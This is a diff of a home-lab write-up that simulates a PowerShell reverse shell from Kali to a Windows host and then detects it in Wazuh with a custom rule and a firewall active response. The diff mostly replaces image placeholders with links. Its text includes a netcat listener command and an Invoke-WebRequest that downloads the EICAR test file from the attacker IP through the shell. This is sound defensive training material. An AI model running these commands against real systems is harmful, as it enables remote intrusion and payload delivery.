@@ -18,12 +18,12 @@ Create a text file and enter the text string from the wiki(save as an exe) or gr
 
 "python3 -m http.server --bind <IP ADDRESS> 80"
 
-11
+![](https://github.com/Fooster171/Wazuh-SEIM-WIP/blob/main/Images/ReverseShell/RS1.png)
 
 
 Next, we will need to start up a netcat listener. Keep the terminal open for our http server and open up a second terminal window. The second terminal window is going to have the command "nc -lvnp 4444".
 
-IMAGE 2
+![](https://github.com/Fooster171/Wazuh-SEIM-WIP/blob/main/Images/ReverseShell/RS2.png)
 
 
 Netcat is now waiting for our connection to be made from the reverse shell. Now we can switch back to our windows user machine. Setting up everything to send an actual phish sounds hard, so we will pretend it happens.
@@ -40,11 +40,11 @@ NOTE: This reverse shell will get blocked by windows defender. For the time bein
 
 From the site above, I edited the second powershell reverse shell command to include the IP address and port of 4444:
 
-IMAGE 3
+![](https://github.com/Fooster171/Wazuh-SEIM-WIP/blob/main/Images/ReverseShell/RS3.png)
 
 Now that the reverse shell is running, we should be able to see the connection being made on our Kali machine.
  
-IMAGE 4
+![](https://github.com/Fooster171/Wazuh-SEIM-WIP/blob/main/Images/ReverseShell/RS4.png)
 
 ## Malware Download
 
@@ -52,13 +52,12 @@ Now that the Kali machine has a reverse shell open, we are going to use the "Inv
 
 `Powershell Invoke-WebRequest -Uri '[http://10.0.2.4:80/EICAR.exe](http://10.0.2.4/EICAR.exe)' -OutFile 'C:\Users\bfoster\Downloads\EICAR.zip'`
 
-IMAGE 5
-
+![](https://github.com/Fooster171/Wazuh-SEIM-WIP/blob/main/Images/ReverseShell/RS5.png)
 
 
 On the windows machine, the EICAR file is now visible in the downloads folder.
 
-IMAGE 6
+![](https://github.com/Fooster171/Wazuh-SEIM-WIP/blob/main/Images/ReverseShell/RS6.png)
 
 
 For some additional traffic, I'm going to do a few basic enumation commands through powershell. On the Kali linux machine's open reverse shell I used the following commands
@@ -78,27 +77,27 @@ For some additional traffic, I'm going to do a few basic enumation commands thro
 
 Opening the Wazuh server UI, I can find that the logs for the powershell commands in our reverse shell were sent to Wazuh. At the top, I also see Windows defender flagging the EICAR.zip file that was dropped on the host machine.
 
-IMAGE 7
+![](https://github.com/Fooster171/Wazuh-SEIM-WIP/blob/main/Images/ReverseShell/RS7.png)
 
 
 Specifically, I can see that these 7 high level detections were made:
 
-IMAGE 8
+![](https://github.com/Fooster171/Wazuh-SEIM-WIP/blob/main/Images/ReverseShell/RS8.png)
 
 
 When examining the logs this one in particular shows the reverse shell being opened:
 
-IMAGE 9
+![](https://github.com/Fooster171/Wazuh-SEIM-WIP/blob/main/Images/ReverseShell/RS9.png)
 
 
 From there, I can drill down further with the "View Surrounding Documents" button. This lead me to see this log which shows the command we executed through our Kali machine to trigger the malware download. In the same log we also see the IP address of the HTTP server(and Kali device) listed through the reverse shell. 
 
-IMAGE 10
+![](https://github.com/Fooster171/Wazuh-SEIM-WIP/blob/main/Images/ReverseShell/RS10.png)
 
 
 Another severe alert that generated was for the EICAR zip file that was created. From the surrounding logs for that event, I can see the powershell command that was issued. 
 
-IMAGE 11
+![](https://github.com/Fooster171/Wazuh-SEIM-WIP/blob/main/Images/ReverseShell/RS11.png)
 
 ## New Detection Rule
 
@@ -128,7 +127,7 @@ This designates a new rule(#100532) as a level 12 event based on event ID 3 for 
 After hitting "Save" and restarting the manager, this type of activity will generate this alert. After re-running the reverse shell again I can see the event:
 
 
-IMAGE12
+![](https://github.com/Fooster171/Wazuh-SEIM-WIP/blob/main/Images/ReverseShell/RS12.png)
 
 ## Active Response 
 
@@ -176,19 +175,19 @@ Windows PS1 File:
 
 Going to Management -> Configuration and selecting the edit options, we need to add the following lines to the Wazuh server's Ossec.conf file. The <Command> block designates which file to run for our "windowsfirewall" command. The <active-response> block designates that the command should run after receiving the rule ID of 100532 which we previously created:
 
-IMAGE13
+![](https://github.com/Fooster171/Wazuh-SEIM-WIP/blob/main/Images/ReverseShell/RS13.png)
 
 We will also need to add the following lines to the group config file for our windows agents:
 
-IMAGE14
+![](https://github.com/Fooster171/Wazuh-SEIM-WIP/blob/main/Images/ReverseShell/RS14.png)
 
 
 Next, I'm going to run a test to see if our active response will work. I re-ran the reverse shell from the windows user machine and generated the following traffic.
 
-IMAGE15
+![](https://github.com/Fooster171/Wazuh-SEIM-WIP/blob/main/Images/ReverseShell/RS15.png)
 
 
 From the screenshot above I can see the network connection to 10.0.2.4(attacker box) and the resulting action to execute the windowsfirewall.ps1 file. From within the windows machine, the new firewall rule is visible:
 
 
-IMAGE16
+![](https://github.com/Fooster171/Wazuh-SEIM-WIP/blob/main/Images/ReverseShell/RS16.png)
